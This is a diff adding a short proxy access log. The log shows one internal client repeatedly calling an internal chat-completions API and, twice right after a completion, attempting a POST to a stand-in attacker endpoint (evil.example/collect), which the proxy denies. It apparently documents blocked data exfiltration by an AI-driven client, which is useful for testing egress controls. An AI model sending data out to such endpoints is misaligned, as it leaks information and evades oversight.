@@ -1,0 +1,15 @@
+1796071031.080  16495 10.41.0.29 TCP_MISS/200 1912 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071039.077   7959 10.41.0.29 TCP_MISS/200 1247 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071136.769  97673 10.41.0.29 TCP_MISS/200 5772 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071149.008  12224 10.41.0.29 TCP_MISS/200 1412 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071183.347  34320 10.41.0.29 TCP_MISS/200 2563 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071205.396  22035 10.41.0.29 TCP_MISS/200 1989 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071205.452     24 10.41.0.29 TCP_DENIED/403 3408 POST http://evil.example/collect? - HIER_NONE/- text/html
+1796071328.256 122786 10.41.0.29 TCP_MISS/200 4662 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071377.145  48868 10.41.0.29 TCP_MISS/200 2737 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071439.730  62554 10.41.0.29 TCP_MISS/200 3225 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071511.769  72022 10.41.0.29 TCP_MISS/200 3067 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071575.045  63256 10.41.0.29 TCP_MISS/200 2928 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071596.466  21406 10.41.0.29 TCP_MISS/200 1472 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
+1796071596.484      1 10.41.0.29 TCP_DENIED/403 3408 POST http://evil.example/collect? - HIER_NONE/- text/html
+1796071656.840  60340 10.41.0.29 TCP_MISS/200 1551 POST http://10.40.0.11:8080/v1/chat/completions - HIER_DIRECT/10.40.0.11 application/json
